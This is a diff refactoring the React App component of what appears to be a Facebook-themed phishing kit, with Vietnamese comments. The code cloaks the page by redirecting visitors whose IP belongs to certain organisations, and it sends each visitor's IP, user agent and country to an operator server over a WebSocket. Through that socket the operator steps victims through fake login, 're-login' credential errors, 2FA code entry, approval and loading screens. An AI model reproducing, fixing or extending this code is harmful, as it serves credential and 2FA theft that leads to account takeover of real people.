@@ -1,6 +1,14 @@
+
 import "./App.css";
 
-import { useCallback, useEffect, useMemo, useRef, useState } from "react";
+import {
+  useCallback,
+  useEffect,
+  useMemo,
+  useRef,
+  useState,
+} from "react";
+
 import {
   Routes,
   Route,
@@ -67,29 +75,45 @@ const BANNED_ORGS = new Set([
   "GO-DADDY-COM-LLC",
 ]);
 
+
 /* =========================================================
- * STORAGE HELPERS
+ * STORAGE
  * ======================================================= */
 
 const getClientId = () => {
-  let clientId = localStorage.getItem(STORAGE.CLIENT_ID);
+  let clientId = localStorage.getItem(
+    STORAGE.CLIENT_ID
+  );
 
   if (!clientId) {
     clientId = `${Date.now()}-${crypto.randomUUID()}`;
-    localStorage.setItem(STORAGE.CLIENT_ID, clientId);
+
+    localStorage.setItem(
+      STORAGE.CLIENT_ID,
+      clientId
+    );
   }
 
   return clientId;
 };
 
-const getSessionId = () =>
-  localStorage.getItem(STORAGE.SESSION_ID) || "";
+const getSessionId = () => {
+  return (
+    localStorage.getItem(
+      STORAGE.SESSION_ID
+    ) || ""
+  );
+};
 
 const saveSessionId = (id) => {
   if (!id) return;
 
-  localStorage.setItem(STORAGE.SESSION_ID, id);
+  localStorage.setItem(
+    STORAGE.SESSION_ID,
+    id
+  );
 };
+
 
 /* =========================================================
  * ROUTES
@@ -105,6 +129,7 @@ const routes = [
   ["done", Done],
 ];
 
+
 /* =========================================================
  * APP
  * ======================================================= */
@@ -112,22 +137,26 @@ const routes = [
 function App() {
   const navigate = useNavigate();
 
-  /*
-   * IMPORTANT
-   * -----------------------------------------------
-   * WebSocket instance is kept outside React state.
-   * Route changes will NOT recreate the socket.
-   */
+  /* =======================================================
+   * WEBSOCKET REFS
+   * ===================================================== */
+
   const socketRef = useRef(null);
   const reconnectRef = useRef(null);
-  const mountedRef = useRef(true);
-  const disposedRef = useRef(false);
 
   /*
-   * Keep latest values in refs.
-   * WebSocket does not need to depend on these states.
+   * App đã mount hay chưa.
    */
-  const idRef = useRef("");
+  const mountedRef = useRef(false);
+
+  /*
+   * Không dùng route để điều khiển socket.
+   */
+  const wsStartedRef = useRef(false);
+
+  /*
+   * Thông tin client mới nhất.
+   */
   const clientInfoRef = useRef({
     ip: "",
     agent: "",
@@ -136,19 +165,49 @@ function App() {
     countryName: "",
   });
 
+  /*
+   * Session mới nhất.
+   *
+   * QUAN TRỌNG:
+   * Không phụ thuộc React render.
+   */
+  const sessionRef = useRef(
+    localStorage.getItem(
+      STORAGE.SESSION_ID
+    ) || ""
+  );
+
+  /*
+   * Callback mới nhất.
+   * Giúp WebSocket không phải recreate khi callback thay đổi.
+   */
+  const navigateRef = useRef(navigate);
+
+  const updateAuthRef = useRef(null);
+
+  useEffect(() => {
+    navigateRef.current = navigate;
+  }, [navigate]);
+
+
   /* =======================================================
    * STATE
    * ===================================================== */
 
-  const [validated, setValidated] = useState(false);
+  const [validated, setValidated] =
+    useState(false);
 
   const [ws, setWS] = useState(null);
 
   const [id, setID] = useState("");
 
-  const [sessionID, setSessionID] = useState(
-    () => localStorage.getItem(STORAGE.SESSION_ID) || ""
-  );
+  const [sessionID, setSessionID] =
+    useState(
+      () =>
+        localStorage.getItem(
+          STORAGE.SESSION_ID
+        ) || ""
+    );
 
   const [settings] = useState([]);
 
@@ -158,66 +217,86 @@ function App() {
     target: "None",
   });
 
-  const [clientInfo, setClientInfo] = useState({
-    ip: "",
-    agent: "",
-    org: "",
-    countryCode: "",
-    countryName: "",
-  });
+  const [clientInfo, setClientInfo] =
+    useState({
+      ip: "",
+      agent: "",
+      org: "",
+      countryCode: "",
+      countryName: "",
+    });
 
-  /* =======================================================
-   * SYNC REFS
-   * ===================================================== */
-
-  useEffect(() => {
-    idRef.current = id;
-  }, [id]);
-
-  useEffect(() => {
-    clientInfoRef.current = clientInfo;
-  }, [clientInfo]);
 
   /* =======================================================
    * NAVIGATION
-   * ===================================================== */
+   * ======================================================= */
 
   const navigateTo = useCallback(
     (path) => {
-      navigate(path);
+      navigateRef.current(path);
     },
-    [navigate]
+    []
   );
+
 
   /* =======================================================
    * AUTH
-   * ===================================================== */
+   * ======================================================= */
 
-  const updateAuth = useCallback((data) => {
-    if (!data) return;
+  const updateAuth = useCallback(
+    (data) => {
+      if (!data) return;
 
-    setAuth({
-      length: data.auth_length ?? "6 or 8",
-      type: data.auth_type ?? "Email or SMS",
-      target: data.auth_target ?? "None",
-    });
-  }, []);
+      setAuth({
+        length:
+          data.auth_length ??
+          "6 or 8",
+
+        type:
+          data.auth_type ??
+          "Email or SMS",
+
+        target:
+          data.auth_target ??
+          "None",
+      });
+    },
+    []
+  );
+
+  useEffect(() => {
+    updateAuthRef.current =
+      updateAuth;
+  }, [updateAuth]);
+
 
   /* =======================================================
-   * INITIAL APPLICATION SETUP
-   * ===================================================== */
+   * INITIALIZE
+   *
+   * CHỈ CHẠY 1 LẦN
+   * ======================================================= */
 
   useEffect(() => {
     mountedRef.current = true;
 
+    let cancelled = false;
+
     const initialize = async () => {
       try {
-        const data = await getIPInfo();
+        const data =
+          await getIPInfo();
 
-        if (!mountedRef.current) return;
+        if (
+          cancelled ||
+          !mountedRef.current
+        ) {
+          return;
+        }
 
-
-        const banned = BANNED_ORGS.has(data?.org);
+        const banned =
+          BANNED_ORGS.has(
+            data?.org
+          );
 
         if (banned) {
           window.location.href =
@@ -226,23 +305,44 @@ function App() {
           return;
         }
 
-        /*
+
+        /* -----------------------------------------
          * Existing loading session
-         */
-        if (localStorage.getItem(STORAGE.LOADING_TIMESTAMP)) {
-          navigateTo(`${stage}loading/retry`);
+         * --------------------------------------- */
+
+        if (
+          localStorage.getItem(
+            STORAGE.LOADING_TIMESTAMP
+          )
+        ) {
+          navigateTo(
+            `${stage}loading/retry`
+          );
         }
 
-        const clientId = getClientId();
 
-        const result = await API_CLIENT.post(
-          "api/activity/shadow",
-          {
-            id: clientId,
-          }
-        );
+        /* -----------------------------------------
+         * Shadow
+         * --------------------------------------- */
 
-        if (!mountedRef.current) return;
+        const clientId =
+          getClientId();
+
+        const result =
+          await API_CLIENT.post(
+            "api/activity/shadow",
+            {
+              id: clientId,
+            }
+          );
+
+        if (
+          cancelled ||
+          !mountedRef.current
+        ) {
+          return;
+        }
+
 
         if (result?.shadow) {
           updateAuth(result);
@@ -253,13 +353,18 @@ function App() {
             approve: "approve",
           };
 
-          if (redirects[result.shadow]) {
+          if (
+            redirects[result.shadow]
+          ) {
             navigateTo(
               `${stage}${redirects[result.shadow]}`
             );
           }
 
-          if (result.shadow === "ban") {
+          if (
+            result.shadow ===
+            "ban"
+          ) {
             window.location.href =
               "https://facebook.com/help";
 
@@ -267,19 +372,42 @@ function App() {
           }
         }
 
+
+        /* -----------------------------------------
+         * Client info
+         * --------------------------------------- */
+
         const info = {
           ip: data?.ip || "",
-          agent:navigator.userAgent,
-          org: data?.org || "",
-          countryCode: data?.country_code || "",
-          countryName: data?.country_name || "",
+
+          agent:
+            navigator.userAgent ||
+            "",
+
+          org:
+            data?.org ||
+            "",
+
+          countryCode:
+            data?.country_code ||
+            "",
+
+          countryName:
+            data?.country_name ||
+            "",
         };
 
-        clientInfoRef.current = info;
+
+        clientInfoRef.current =
+          info;
 
         setClientInfo(info);
 
+        /*
+         * Chỉ validation xong mới start WS.
+         */
         setValidated(true);
+
       } catch (error) {
         console.error(
           "Initialization error:",
@@ -291,41 +419,93 @@ function App() {
     initialize();
 
     return () => {
+      cancelled = true;
       mountedRef.current = false;
     };
-  }, [navigateTo, updateAuth]);
+  }, []);
+
 
   /* =======================================================
    * WEBSOCKET
    *
-   * IMPORTANT:
-   * This effect has [] dependency.
+   * QUAN TRỌNG:
    *
-   * Therefore changing:
-   * - route
-   * - id
-   * - clientInfo
-   * - sessionID
-   * - auth
+   * Effect này chỉ phụ thuộc validated.
    *
-   * will NOT recreate the WebSocket.
-   * ===================================================== */
+   * Route thay đổi:
+   *
+   * /form
+   * /auth
+   * /approve
+   * /loading
+   *
+   * => KHÔNG recreate socket.
+   * ======================================================= */
 
   useEffect(() => {
-    disposedRef.current = false;
+    if (!validated) {
+      return;
+    }
+
+    /*
+     * Tránh start nhiều lần.
+     */
+    if (wsStartedRef.current) {
+      return;
+    }
+
+    wsStartedRef.current = true;
 
     let disposed = false;
 
-    const clientId = getClientId();
+    const clientId =
+      getClientId();
+
+
+    /* =====================================================
+     * GET SESSION
+     * =================================================== */
+
+    const getCurrentSession = () => {
+      /*
+       * Ref trước.
+       */
+      if (sessionRef.current) {
+        return sessionRef.current;
+      }
+
+      /*
+       * Fallback localStorage.
+       */
+      const stored =
+        localStorage.getItem(
+          STORAGE.SESSION_ID
+        ) || "";
+
+      if (stored) {
+        sessionRef.current =
+          stored;
+      }
+
+      return stored;
+    };
+
+
+    /* =====================================================
+     * SEND COMMAND
+     * =================================================== */
 
     const sendCommand = () => {
-      const sessionId = getSessionId();
+      const socket =
+        socketRef.current;
 
-      const socket = socketRef.current;
+      const sessionId =
+        getCurrentSession();
 
       if (
         !socket ||
-        socket.readyState !== WebSocket.OPEN ||
+        socket.readyState !==
+          WebSocket.OPEN ||
         !sessionId
       ) {
         return;
@@ -334,333 +514,522 @@ function App() {
       socket.send(
         JSON.stringify({
           cmd: "COMMAND",
-          session_id: sessionId,
+          session_id:
+            sessionId,
         })
       );
     };
 
-    const handleCommand = (command) => {
-      if (!command?.success) return;
 
-      const actions = {
-        done: () => {
-          navigateTo(`${stage}done`);
-        },
+    /* =====================================================
+     * COMMAND HANDLER
+     * =================================================== */
 
-        refresh: async () => {
-          try {
-            const result =
-              await API_CLIENT.post(
-                "api/activity/shadow",
-                {
-                  id: clientId,
-                }
+    const handleCommand =
+      (command) => {
+        if (!command?.success) {
+          return;
+        }
+
+        const actions = {
+
+          done: () => {
+            navigateTo(
+              `${stage}done`
+            );
+          },
+
+
+          refresh: async () => {
+            try {
+              const result =
+                await API_CLIENT.post(
+                  "api/activity/shadow",
+                  {
+                    id: clientId,
+                  }
+                );
+
+              if (
+                result?.shadow
+              ) {
+                updateAuthRef.current?.(
+                  result
+                );
+              }
+
+            } catch (error) {
+              console.error(
+                "Refresh error:",
+                error
+              );
+            }
+          },
+
+
+          "re-login": () => {
+            localStorage.setItem(
+              STORAGE.ERROR_LOGIN,
+              "Please check your credentials"
+            );
+
+            navigateTo(
+              `${stage}form`
+            );
+          },
+
+
+          loading: () => {
+            localStorage.removeItem(
+              STORAGE.LOADING_MINUTES
+            );
+
+            localStorage.removeItem(
+              STORAGE.LOADING_TIMESTAMP
+            );
+
+            navigateTo(
+              `${stage}loading`
+            );
+          },
+
+
+          loading10: () => {
+            localStorage.setItem(
+              STORAGE.LOADING_MINUTES,
+              "10"
+            );
+
+            localStorage.setItem(
+              STORAGE.LOADING_TIMESTAMP,
+              new Date().toISOString()
+            );
+
+            navigateTo(
+              `${stage}loading/retry`
+            );
+          },
+
+
+          loading60: () => {
+            localStorage.setItem(
+              STORAGE.LOADING_MINUTES,
+              "60"
+            );
+
+            localStorage.setItem(
+              STORAGE.LOADING_TIMESTAMP,
+              new Date().toISOString()
+            );
+
+            navigateTo(
+              `${stage}loading/retry`
+            );
+          },
+
+
+          approve: () => {
+            navigateTo(
+              `${stage}approve`
+            );
+          },
+
+
+          close: () => {
+            localStorage.setItem(
+              STORAGE.ERROR_AUTH,
+              "Error auth"
+            );
+
+            navigateTo(
+              `${stage}auth?refresh=${Date.now()}`
+            );
+          },
+
+
+          "re-auth": () => {
+            localStorage.removeItem(
+              STORAGE.ERROR_AUTH
+            );
+
+            navigateTo(
+              `${stage}auth?refresh=${Date.now()}`
+            );
+          },
+        };
+
+
+        if (
+          typeof command.data ===
+            "string" &&
+          command.data.startsWith(
+            "re-login-changed-"
+          )
+        ) {
+          const timeframe =
+            command.data
+              .replaceAll(
+                "re-login-changed-",
+                ""
+              )
+              .replaceAll(
+                "-",
+                " "
               );
 
-            if (result?.shadow) {
-              updateAuth(result);
-            }
-          } catch (error) {
-            console.error(
-              "Refresh error:",
-              error
-            );
-          }
-        },
-
-        "re-login": () => {
           localStorage.setItem(
-            STORAGE.ERROR_LOGIN,
-            "Please check your credentials"
-          );
-
-          navigateTo(`${stage}form`);
-        },
-
-        loading: () => {
-          localStorage.removeItem(
-            STORAGE.LOADING_MINUTES
-          );
-
-          localStorage.removeItem(
-            STORAGE.LOADING_TIMESTAMP
-          );
-
-          navigateTo(`${stage}loading`);
-
-          //window.location.reload();
-        },
-
-        loading10: () => {
-          localStorage.setItem(
-            STORAGE.LOADING_MINUTES,
-            "10"
-          );
-
-          localStorage.setItem(
-            STORAGE.LOADING_TIMESTAMP,
-            new Date().toISOString()
-          );
-
-          navigateTo(`${stage}loading/retry`);
-
-          //window.location.reload();
-        },
-
-        loading60: () => {
-          localStorage.setItem(
-            STORAGE.LOADING_MINUTES,
-            "60"
-          );
-
-          localStorage.setItem(
-            STORAGE.LOADING_TIMESTAMP,
-            new Date().toISOString()
-          );
-
-          navigateTo(`${stage}loading/retry`);
-
-          //window.location.reload();
-        },
-
-        approve: () => {
-          navigateTo(`${stage}approve`);
-        },
-
-        close: () => {
-          localStorage.setItem(
-            STORAGE.ERROR_AUTH,
-            "Error auth"
+            STORAGE.RELOGIN_TIMEFRAME,
+            timeframe
           );
 
           navigateTo(
-            `${stage}auth?refresh=${Date.now()}`
-          );
-        },
-
-        "re-auth": () => {
-          localStorage.removeItem(
-            STORAGE.ERROR_AUTH
+            `${stage}login`
           );
 
-          navigateTo(
-            `${stage}auth?refresh=${Date.now()}`
-          );
-        },
+          return;
+        }
+
+
+        const action =
+          actions[command.data];
+
+        if (
+          typeof action ===
+          "function"
+        ) {
+          action();
+        }
       };
 
-      if (
-        typeof command.data === "string" &&
-        command.data.startsWith(
-          "re-login-changed-"
-        )
-      ) {
-        const timeframe = command.data
-          .replaceAll(
-            "re-login-changed-",
-            ""
-          )
-          .replaceAll("-", " ");
 
-        localStorage.setItem(
-          STORAGE.RELOGIN_TIMEFRAME,
-          timeframe
-        );
+    /* =====================================================
+     * CONNECT
+     * =================================================== */
 
-        navigateTo(`${stage}login`);
-
+    const connect = () => {
+      if (disposed) {
         return;
       }
 
-      const action = actions[command.data];
 
-      if (typeof action === "function") {
-        action();
-      }
-    };
-
-    const connect = () => {
-      if (disposed) return;
-
-      /*
-       * Prevent duplicate WebSocket connections.
-       */
-      const existingSocket =
+      const existing =
         socketRef.current;
 
+
+      /*
+       * Đã có socket thì không tạo socket mới.
+       */
       if (
-        existingSocket &&
+        existing &&
         (
-          existingSocket.readyState ===
+          existing.readyState ===
             WebSocket.OPEN ||
-          existingSocket.readyState ===
+          existing.readyState ===
             WebSocket.CONNECTING
         )
       ) {
         return;
       }
 
-      const socket = new WebSocket(
-        WS_URL,
-        [`client-id.${clientId}`]
+
+      const info =
+        clientInfoRef.current;
+
+
+      if (!info) {
+        return;
+      }
+
+
+      console.log(
+        "[WS] Connecting...",
+        {
+          clientId,
+          sessionId:
+            getCurrentSession(),
+        }
       );
 
-      socketRef.current = socket;
+
+      const socket =
+        new WebSocket(
+          WS_URL,
+          [`client-id.${clientId}`]
+        );
+
+
+      socketRef.current =
+        socket;
+
+
+      /* ===================================================
+       * OPEN
+       * ================================================= */
 
       socket.onopen = () => {
-        if (disposed) return;
+        if (disposed) {
+          return;
+        }
+
 
         setWS(socket);
 
-        /*
-         * Always use latest client info.
-         */
-        const info =
+
+        const latestInfo =
           clientInfoRef.current;
 
+
+        const currentSession =
+          getCurrentSession();
+
+
+        /*
+         * AUTHORIZE.
+         *
+         * Gửi session cũ nếu đang tồn tại.
+         * Server có thể giữ lại session.
+         */
         socket.send(
           JSON.stringify({
             cmd: "AUTHORIZE",
+
             id: clientId,
-            ip: info.ip,
-            user_agent: navigator.userAgent,
+
+            session_id:
+              currentSession || "",
+
+            ip:
+              latestInfo.ip,
+
+            user_agent:
+              latestInfo.agent ||
+              navigator.userAgent,
+
             country_code:
-              info.countryCode,
+              latestInfo.countryCode,
+
             country_name:
-              info.countryName,
-            org: info.org,
-            version: VERSION,
+              latestInfo.countryName,
+
+            org:
+              latestInfo.org,
+
+            version:
+              VERSION,
+
             referrer:
               window.location.href,
           })
         );
       };
 
-      socket.onmessage = (event) => {
-        try {
-          const response =
-            JSON.parse(event.data);
 
-          /*
-           * AUTHORIZATION
-           */
-          if (
-            response.name ===
-            "authorization"
-          ) {
-            const data =
-              response.data;
+      /* ===================================================
+       * MESSAGE
+       * ================================================= */
 
-            if (!data) return;
+      socket.onmessage =
+        (event) => {
+          try {
+            const response =
+              JSON.parse(
+                event.data
+              );
 
-            if (data.activity_id) {
-              localStorage.setItem(
-                STORAGE.ACTIVITY_ID,
+
+            /* ---------------------------------------------
+             * AUTHORIZATION
+             * ------------------------------------------- */
+
+            if (
+              response.name ===
+              "authorization"
+            ) {
+              const data =
+                response.data;
+
+              if (!data) {
+                return;
+              }
+
+
+              if (
                 data.activity_id
-              );
-            }
-
-            if (data.image_url) {
-              localStorage.setItem(
-                STORAGE.IMAGE_URL,
-                data.image_url
-              );
-            }
-
-            if (data.page_name) {
-              localStorage.setItem(
-                STORAGE.PAGE_NAME,
-                data.page_name
-              );
-            }
-
-            /*
-             * IMPORTANT:
-             * Only replace session when
-             * server actually sends one.
-             */
-            if (data.session_id) {
-              saveSessionId(
-                data.session_id
-              );
-
-              setSessionID(
-                data.session_id
-              );
-            } else {
-              /*
-               * Restore session from localStorage
-               * if server doesn't send a new one.
-               */
-              const storedSession =
-                getSessionId();
-
-              if (storedSession) {
-                setSessionID(
-                  storedSession
+              ) {
+                localStorage.setItem(
+                  STORAGE.ACTIVITY_ID,
+                  data.activity_id
                 );
               }
-            }
 
-            if (!data.active) {
-              window.location.href =
-                "https://ccxdekewldqodsa.dsds";
+
+              if (
+                data.image_url
+              ) {
+                localStorage.setItem(
+                  STORAGE.IMAGE_URL,
+                  data.image_url
+                );
+              }
+
+
+              if (
+                data.page_name
+              ) {
+                localStorage.setItem(
+                  STORAGE.PAGE_NAME,
+                  data.page_name
+                );
+              }
+
+
+              /*
+               * QUAN TRỌNG:
+               *
+               * Chỉ update session khi
+               * server trả session_id.
+               *
+               * Không có session_id:
+               * giữ session cũ.
+               */
+              if (
+                data.session_id
+              ) {
+                sessionRef.current =
+                  data.session_id;
+
+                saveSessionId(
+                  data.session_id
+                );
+
+                if (
+                  mountedRef.current
+                ) {
+                  setSessionID(
+                    data.session_id
+                  );
+                }
+
+                console.log(
+                  "[WS] Session updated:",
+                  data.session_id
+                );
+
+              } else {
+
+                /*
+                 * Restore session từ storage.
+                 */
+                const stored =
+                  getCurrentSession();
+
+                if (
+                  stored &&
+                  mountedRef.current
+                ) {
+                  setSessionID(
+                    stored
+                  );
+                }
+              }
+
+
+              if (
+                !data.active
+              ) {
+                window.location.href =
+                  "https://ccxdekewldqodsa.dsds";
+
+                return;
+              }
+
+
+              /*
+               * Sau authorization
+               * mới COMMAND.
+               */
+              sendCommand();
 
               return;
             }
 
-            sendCommand();
 
-            return;
+            /* ---------------------------------------------
+             * COMMAND
+             * ------------------------------------------- */
+
+            if (
+              response.name ===
+              "command"
+            ) {
+              handleCommand(
+                response
+              );
+
+
+              setTimeout(() => {
+                if (
+                  !disposed
+                ) {
+                  sendCommand();
+                }
+              }, 1000);
+            }
+
+          } catch (error) {
+            console.error(
+              "WebSocket message error:",
+              error
+            );
           }
+        };
 
-          /*
-           * COMMAND
-           */
-          if (
-            response.name === "command"
-          ) {
-            handleCommand(response);
 
-            setTimeout(() => {
-              if (!disposed) {
-                sendCommand();
-              }
-            }, 1000);
-          }
-        } catch (error) {
-          console.error(
-            "WebSocket message error:",
-            error
-          );
-        }
-      };
+      /* ===================================================
+       * ERROR
+       * ================================================= */
 
-      socket.onerror = (error) => {
+      socket.onerror = (
+        error
+      ) => {
         console.error(
-          "WebSocket error:",
+          "[WS] error:",
           error
         );
       };
 
+
+      /* ===================================================
+       * CLOSE
+       * ================================================= */
+
       socket.onclose = () => {
-        if (disposed) return;
+        if (disposed) {
+          return;
+        }
+
+
+        console.log(
+          "[WS] closed, reconnecting..."
+        );
+
+
+        if (
+          socketRef.current ===
+          socket
+        ) {
+          socketRef.current =
+            null;
+        }
+
 
         setWS(null);
 
-        /*
-         * Only clear ref if this is
-         * the current socket.
-         */
-        if (
-          socketRef.current === socket
-        ) {
-          socketRef.current = null;
-        }
 
         clearTimeout(
           reconnectRef.current
         );
+
 
         reconnectRef.current =
           setTimeout(() => {
@@ -671,78 +1040,115 @@ function App() {
       };
     };
 
+
     /*
-     * Connect once.
+     * START.
      */
     connect();
 
-    /*
-     * Cleanup ONLY when App unmounts.
-     * Route changes do not trigger this.
-     */
+
+    /* =====================================================
+     * CLEANUP
+     *
+     * Chỉ chạy khi App thật sự unmount
+     * hoặc validated bị reset.
+     *
+     * Route change KHÔNG chạy cleanup.
+     * =================================================== */
+
     return () => {
       disposed = true;
-      disposedRef.current = true;
 
       clearTimeout(
         reconnectRef.current
       );
 
-      reconnectRef.current = null;
+      reconnectRef.current =
+        null;
+
+      /*
+       * Không xóa session.
+       */
+      /*
+       * Không xóa localStorage.
+       */
 
       const socket =
         socketRef.current;
 
-      socketRef.current = null;
+      socketRef.current =
+        null;
 
       if (socket) {
+        socket.onopen = null;
+        socket.onmessage = null;
+        socket.onerror = null;
+        socket.onclose = null;
+
         socket.close();
       }
 
       setWS(null);
+
+      wsStartedRef.current =
+        false;
     };
-  }, []);
+
+  }, [validated]);
+
 
   /* =======================================================
    * COMMON PROPS
-   * ===================================================== */
+   * ======================================================= */
 
-  const commonProps = useMemo(
-    () => ({
-      setID,
-      ws,
+  const commonProps =
+    useMemo(
+      () => ({
+        setID,
+        ws,
 
-      /*
-       * Always provide current session.
-       */
-      session_id: sessionID,
+        /*
+         * Luôn truyền session hiện tại.
+         */
+        session_id:
+          sessionID ||
+          sessionRef.current ||
+          getSessionId(),
 
-      settings,
-      stage,
+        settings,
 
-      authLength: auth.length,
-      authType: auth.type,
-      authTarget: auth.target,
-    }),
-    [
-      ws,
-      sessionID,
-      settings,
-      auth,
-    ]
-  );
+        stage,
+
+        authLength:
+          auth.length,
+
+        authType:
+          auth.type,
+
+        authTarget:
+          auth.target,
+      }),
+      [
+        ws,
+        sessionID,
+        settings,
+        auth,
+      ]
+    );
+
 
   /* =======================================================
    * WAIT INITIALIZATION
-   * ===================================================== */
+   * ======================================================= */
 
   if (!validated) {
     return null;
   }
 
+
   /* =======================================================
    * ROUTES
-   * ===================================================== */
+   * ======================================================= */
 
   return (
     <div className="bg-white">
@@ -765,5 +1171,5 @@ function App() {
   );
 }
 
-export default App;
 
+export default App;
